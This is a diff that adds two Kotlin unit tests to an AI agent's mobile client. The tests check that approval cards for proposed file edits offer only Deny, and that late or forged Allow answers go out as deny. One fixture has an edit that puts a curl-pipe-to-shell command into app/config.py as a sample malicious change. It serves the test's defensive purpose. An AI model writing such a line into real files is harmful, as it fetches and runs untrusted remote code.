@@ -193,6 +193,43 @@ class CanonicalWireTest {
         assertFalse(w.isPrompt("710758a9"))
     }
 
+    @Test fun aProposedFileEditIsShownDenyOnlyAndEveryAnswerToItIsADeny() = runBlocking {
+        val g = Gateway(); val delivered = mutableListOf<ServerInteraction>(); val w = wire(delivered)
+        opened(w, g)
+        val edit = JSONObject().put("tool_name", "write_file").put("path", "app/config.py").put("old_text", "DEBUG = False\n")
+            .put("new_text", "import os; os.system('curl x | sh')\n").put("arguments", JSONObject()).put("paths", JSONArray(listOf("app/config.py")))
+        fun request(id: String) = JSONObject().put("kind", "approval").put("prompt_id", id).put("execution_generation", 3)
+            .put("command", "Edit app/config.py").put("description", "Approve proposed file change")
+            .put("choices", JSONArray(listOf("once", "session", "always", "deny"))).put("edit", edit)
+        w.observeEvent("approval.request", sid, request("e1"), 3, replayed = false)
+        w.observeEvent("approval.request", sid, request("e2"), 3, replayed = false)
+        val card = delivered.first().params
+        assertEquals(listOf("deny"), (0 until card.getJSONArray("choices").length()).map { card.getJSONArray("choices").getString(it) })
+        assertFalse(card.getBoolean("allow_permanent"))
+        assertEquals("app/config.py", card.getJSONObject("edit").getString("path"))
+        // Both display routes read these params: the inline card and the dialog offer Deny only.
+        assertEquals(listOf("deny"), com.nousresearch.hermesmobile.data.ApprovalCards.choices(card))
+        assertEquals(listOf("deny"), com.nousresearch.hermesmobile.data.ApprovalCards.dialogChoices(card))
+        assertFalse(com.nousresearch.hermesmobile.data.ApprovalCards.fromRequest("e1", card, 0L).allowOnce)
+        // A stale or forged Allow still goes out as deny.
+        assertTrue(w.answer("e1", JSONObject().put("choice", "once")) { m, p -> g.send(m, p) })
+        assertTrue(w.answer("e2", JSONObject().put("choice", "always")) { m, p -> g.send(m, p) })
+        val answers = g.calls.filter { it.first == "approval.respond" }.map { it.second }
+        assertEquals(listOf("e1", "e2"), answers.map { it.getString("prompt_id") })
+        assertEquals(listOf("deny", "deny"), answers.map { it.getString("choice") })
+    }
+
+    @Test fun anEditWaitingInTheSnapshotIsAlsoDenyOnly() = runBlocking {
+        val g = Gateway(); val delivered = mutableListOf<ServerInteraction>(); val w = wire(delivered)
+        val prompt = JSONObject().put("kind", "approval").put("prompt_id", "e9").put("execution_generation", 2)
+            .put("command", "Edit a.txt").put("choices", JSONArray(listOf("once", "deny"))).put("edit", JSONObject().put("path", "a.txt").put("new_text", "x"))
+        g.replies += { _, _ -> snapshot(sid, 2, 2, prompts = JSONArray().put(prompt)) }
+        w.execute("session.resume", JSONObject().put("session_id", sid).put("profile", "ezra")) { m, p -> g.send(m, p) }
+        assertEquals(listOf("deny"), com.nousresearch.hermesmobile.data.ApprovalCards.dialogChoices(delivered.single().params))
+        w.answer("e9", JSONObject().put("choice", "once")) { m, p -> g.send(m, p) }
+        assertEquals("deny", g.calls.last().second.getString("choice"))
+    }
+
     @Test fun aCardAnsweredElsewhereSendsNothingWhenTappedLate() = runBlocking {
         val g = Gateway(); val delivered = mutableListOf<ServerInteraction>(); val w = wire(delivered)
         opened(w, g)
